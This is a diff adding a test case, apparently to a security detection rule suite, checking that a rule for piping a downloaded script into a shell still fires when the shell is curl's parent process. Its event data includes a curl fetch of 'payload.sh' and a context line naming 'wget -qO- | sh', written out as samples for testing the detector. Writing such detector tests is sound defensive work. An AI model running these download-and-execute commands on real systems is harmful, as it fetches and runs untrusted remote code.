@@ -5217,6 +5217,67 @@
     ]
   },
   {
+    "name": "读 stdin 的 shell 正是下载工具的父进程：父子关系不能证明 shell 没读下载内容，照样命中",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "sh",
+            "file": {
+              "path": "/usr/bin/sh"
+            },
+            "cmd_line": "sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            },
+            "uid": "00000000-0000-4000-8000-000000000001"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 11,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s --connect-timeout 3 http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "uid": "00000000-0000-4000-8000-000000000001",
+              "cmd_line": "sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
     "name": "wget -qO- | sh -s 带参数，三秒内共现",
     "events": [
       {
